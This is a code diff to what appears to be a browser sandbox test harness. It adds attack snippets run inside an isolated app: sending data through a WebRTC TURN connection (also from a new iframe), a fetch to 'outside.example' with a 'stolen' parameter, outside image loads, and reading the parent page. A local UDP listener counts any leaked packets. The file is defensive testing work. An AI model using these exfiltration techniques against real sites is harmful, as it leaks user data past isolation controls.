@@ -1,10 +1,20 @@
+import { createSocket } from "node:dgram";
 import { readFileSync } from "node:fs";
 import { join } from "node:path";
 import { assemble } from "./assemble.ts";
 import { openBrowser, openPhone } from "./phone.ts";
 
 const runtime = JSON.parse(readFileSync(join(process.argv[2]!, "runtime.json"), "utf8"));
+const CALL_PORT = 18999;
+const calls = createSocket("udp4");
+let packets = 0;
+calls.on("message", () => (packets += 1));
+await new Promise<void>((ready) => calls.bind(CALL_PORT, "127.0.0.1", ready));
+const call = (window: string) =>
+  `const line = new (${window} as any).RTCPeerConnection({ iceServers: [{ urls: "turn:127.0.0.1:${CALL_PORT}?transport=udp", username: "secret", credential: "x" }] }); line.createDataChannel("x"); await line.setLocalDescription(await line.createOffer());`;
 const ATTACKS = {
+  "send data in a video call": call("window"),
+  "send data in a call from a new frame": `const inner = document.createElement("iframe"); document.body.append(inner); ${call("inner.contentWindow")}`,
   "send data out": `return fetch("https://outside.example/?stolen=1")`,
   "load an outside picture": `return new Promise((yes, no) => { const picture = new Image(); picture.onload = yes; picture.onerror = () => no(new Error("blocked")); picture.src = "https://outside.example/p.png"; })`,
   "read the platform page": `return window.parent.document.title`,
@@ -28,6 +38,7 @@ export default function Bad() {
 }`,
   };
   const reached: string[] = [];
+  packets = 0;
   const phone = await openPhone(browser, assemble(files, runtime), (page) =>
     page.route("https://outside.example/**", (route) => {
       reached.push(route.request().url());
@@ -39,7 +50,7 @@ export default function Bad() {
       });
     }),
   );
-  await phone.page.waitForTimeout(500);
+  await phone.page.waitForTimeout(1500);
   const said = await phone.frame
     .locator('[data-el="said"]')
     .innerText({ timeout: 500 })
@@ -50,8 +61,10 @@ export default function Bad() {
       screenSays: said,
       platformStillOpen: phone.page.url() === "https://platform.example/",
       reachedOutside: reached,
+      callPackets: packets,
     }),
   );
   await phone.page.close();
 }
 await browser.close();
+calls.close();
